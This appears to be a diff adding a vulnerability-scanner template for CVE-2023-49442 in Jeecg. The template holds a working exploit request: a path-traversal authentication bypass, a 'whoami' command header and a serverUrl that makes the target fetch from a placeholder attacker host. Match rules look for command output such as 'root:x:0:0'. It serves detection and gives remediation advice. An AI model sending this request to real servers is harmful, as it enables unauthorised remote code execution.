@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2556
+CVEId: CVE-2023-49442
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /jeecg/api/../jeecgFormDemoController.do?interfaceTest=
+    Headers: |-
+      cmd: whoami
+      Content-Type: application/x-www-form-urlencoded
+    PostData: serverUrl=http://<your-vps-ip>:8081/poc.txt&requestBody=123&requestMethod=GET
+    AdditionalParams: ""
+    Remark: 探测请求：命令注入回显命令输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: "uid=\ngid=\nnt authority\\\nnt authority\\system\nnt-authority\nWindows IP Configuration\nEthernet adapter\nPPP adapter\nroot:x:0:0\nLinux version\ntotal \nDirectory of"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - rce
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Jeecg jeecgFormDemoController JNDI 代码执行漏洞 CVE-2023-49442
+    Description: |-
+      Jeecg 4.0及之前版本中，由于 /api 接口鉴权时未过滤路径遍历，攻击者可构造包含 ../ 的url绕过鉴权。攻击者可构造恶意请求利用 jeecgFormDemoController.do?interfaceTest 接口进行 jndi 注入攻击，实现远程代码执行。 Jeecg（J2EE Code Generation）是开源的代码生成平台，目前官方已停止维护。注：Jeecg 与 Jeecg-boot 非相同应用。 参考链接： + https://xz.aliyun.com/t/13283
+      命令注入回显命令输出，响应命中任一命令输出特征（uid=/nt authority/ipconfig 等）即判定。
+      命令被禁用、输出被吞或接口需鉴权时漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: Jeecg jeecgFormDemoController JNDI 代码执行漏洞 CVE-2023-49442
+  en:
+    Name: Jeecg Remote Command Execution (Echo)
+    Description: |-
+      Command injection echoing command output; any command-output signature (uid=/nt authority/ipconfig etc.) confirms it.
+      Misses when command execution is disabled or output is swallowed; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Jeecg
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2023-49442
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
